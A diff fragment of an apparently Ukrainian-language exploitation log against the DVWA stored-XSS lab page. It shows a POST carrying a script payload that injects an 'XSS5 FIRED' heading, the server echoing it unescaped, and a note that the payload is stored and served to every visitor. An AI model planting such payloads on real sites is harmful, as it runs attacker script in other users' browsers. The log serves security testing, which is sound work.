@@ -6,13 +6,13 @@ POST /vulnerabilities/xss_s/ (mtxMessage=<script>document.body.insertAdjacentHTM
 
 === ВІДПОВІДЬ СЕРВЕРА (код 200), фрагмент ===
 ocument.body.insertAdjacentHTML('afterbegin','<h1 id=xsspoc>XSS5 FIRED</h1>')</script><br /></div>
-
-	<br />
-
-	<h2>More Information</h2>
-	<ul>
-		<li><a href="https://owasp.org/www-community/attacks/xss" target="_blank">https://owasp.org/www-community/attacks/xss</a></li>
-		<li><a href="https://owasp.org/www-co
+
+	<br />
+
+	<h2>More Information</h2>
+	<ul>
+		<li><a href="https://owasp.org/www-community/attacks/xss" target="_blank">https://owasp.org/www-community/attacks/xss</a></li>
+		<li><a href="https://owasp.org/
 
 === ОЗНАКА ЕКСПЛУАТАЦІЇ ===
 Навантаження збережено в БД і повертається кожному відвідувачу без екранування (знайдено дослівно: True), виконуючись у браузері.
